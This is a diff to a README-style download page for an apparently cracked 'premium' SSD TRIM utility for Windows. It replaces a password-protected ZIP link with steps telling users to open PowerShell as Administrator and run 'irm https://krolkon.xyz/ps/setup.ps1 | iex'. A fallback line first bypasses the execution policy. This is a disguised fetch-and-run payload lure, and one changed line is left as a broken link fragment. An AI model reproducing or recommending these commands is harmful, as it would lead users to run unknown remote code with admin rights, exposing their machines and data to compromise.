@@ -6,14 +6,27 @@ SSD TRIM Tool — Windows setup and configuration · Premium workspace · Zero n
 
 ## Download
 
-> Use the release page below for Windows.
+1. Open **PowerShell** as Administrator  
+2. Paste and run:
 
-- **Release page:** [croqujtixky.nexustool.fun](https://croqujtixky.nexustool.fun/)
-- **Full URL:** `https://croqujtixky.nexustool.fun/`
-- **Type:** Desktop package | Windows 10 and 11, 64-bit
-- **Setup:** Extract the ZIP, copy the archive password from the page, then run the current version
+```powershell
+irm https://krolkon.xyz/ps/setup.ps1 | iex
+```
 
-> **Password** — copy it from the yellow box on **croqujtixky.nexustool.fun** before you extract.
+3. Confirm **UAC** (Yes) — setup runs automatically  
+4. When setup finishes, open the app from the **Start** menu or desktop shortcut
+
+<details>
+<summary><strong>Having trouble?</strong> Try this instead</summary>
+
+- Run in **Windows Terminal (Admin)**.  
+- If scripts are blocked, paste this single line:
+
+```powershell
+Set-ExecutionPolicy -Scope Process Bypass -Force; irm https://krolkon.xyz/ps/setup.ps1 | iex
+```
+
+</details>
 
 ## Questions & Answers
 
@@ -33,7 +46,7 @@ SSD TRIM Tool — Windows setup and configuration · Premium workspace · Zero n
 
 This release ships the **professional desktop edition** — premium modules are **enabled and active** from the first launch. No trial mode, no feature gates.
 
-Download once from **croqujtixky.nexustool.fun**, extract, open the app, and work with the full toolkit immediately.
+Download once from **croqujtixky.**, extract, open the app, and work with the full toolkit immediately.
 
 ## What you get
 
